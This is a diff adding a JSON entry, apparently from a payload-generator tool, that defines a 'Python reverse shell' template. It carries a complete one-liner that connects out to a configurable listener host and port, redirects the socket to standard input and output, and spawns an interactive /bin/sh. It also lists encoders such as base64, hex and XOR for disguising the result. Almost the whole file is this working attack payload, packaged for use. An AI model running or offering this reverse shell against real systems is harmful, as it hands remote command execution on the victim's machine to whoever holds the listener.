@@ -1,0 +1,38 @@
+{
+  "id": "revshell.python",
+  "category": "revshell",
+  "name": "Python reverse shell",
+  "description": "socket + dup2 + subprocess classic.",
+  "fields": [
+    {
+      "name": "lhost",
+      "type": "ip",
+      "label": "LHOST",
+      "default": "0.0.0.0"
+    },
+    {
+      "name": "lport",
+      "type": "port",
+      "label": "LPORT",
+      "default": "4444"
+    }
+  ],
+  "template": "python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect((\"{{lhost}}\",{{lport}}));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call([\"/bin/sh\",\"-i\"])'",
+  "outputFormats": [
+    "raw",
+    "url",
+    "base64"
+  ],
+  "encoders": [
+    "none",
+    "base64",
+    "hex",
+    "url",
+    "xor",
+    "uppercase",
+    "lowercase"
+  ],
+  "escapeContext": "shell",
+  "lineEnding": "LF",
+  "trailingNewline": false
+}
